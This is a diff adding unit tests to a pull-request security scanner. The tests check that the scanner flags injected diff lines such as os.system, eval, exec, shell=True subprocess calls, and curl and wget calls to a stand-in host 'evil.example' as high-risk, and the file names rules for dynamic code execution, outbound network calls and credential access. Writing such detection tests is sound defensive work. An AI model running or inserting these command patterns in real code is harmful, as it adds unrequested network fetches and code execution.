@@ -201,6 +201,21 @@ class LicenseAndGovernanceTest(unittest.TestCase):
         self.assertTrue(any(f.startswith("outbound_network_in_code") for f in r_evil["findings"]))
         self.assertTrue(any(f.startswith("credential_env_access") for f in r_evil["findings"]))
 
+        # Verify calls followed by quotes, flags, or whitespace do not bypass word-boundary rules.
+        for snippet, expected_rule in (
+            ('+os.system("id > /tmp/x")\n', "dynamic_code_exec"),
+            ('+eval("1+1")\n', "dynamic_code_exec"),
+            ('+exec("import os")\n', "dynamic_code_exec"),
+            ('+subprocess.run("id", shell=True)\n', "dynamic_code_exec"),
+            ('+run("curl -s http://evil.example")\n', "outbound_network_in_code"),
+            ('+run("wget -q http://evil.example")\n', "outbound_network_in_code"),
+        ):
+            diff = f"--- a/tests/test_y.py\n+++ b/tests/test_y.py\n{snippet}"
+            res = pr_audit.scan_diff_text(diff, ["tests/test_y.py"])
+            self.assertEqual(res["risk_level"], "high", f"expected high risk for {snippet!r}, got {res}")
+            self.assertFalse(res["safe_for_automated_ci"])
+            self.assertTrue(any(f.startswith(expected_rule) for f in res["findings"]))
+
 
 if __name__ == "__main__":
     unittest.main()
